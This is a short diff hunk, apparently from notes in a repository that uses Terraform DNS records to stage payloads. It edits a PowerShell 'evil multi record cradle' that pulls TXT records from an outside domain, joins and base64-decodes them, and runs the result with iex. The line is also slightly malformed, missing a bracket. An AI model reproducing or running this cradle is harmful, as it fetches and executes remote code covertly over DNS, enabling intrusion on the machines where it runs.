@@ -36,5 +36,5 @@ resource "digitalocean_record" "doninjatxt1" {
 ```
 # Even more evil multi record cradle
 ```
-$z='';$n=1..2;ForEach ($i in $n) { $z += ((resolve-dnsname -type txt ms$icrapdomain.org).strings) }; iex((System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($z))))
+$z='';$n=1..2;ForEach ($i in $n) { $z += ((resolve-dnsname -type txt $icrapdomain.org).strings) }; iex((System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($z))))
 ```
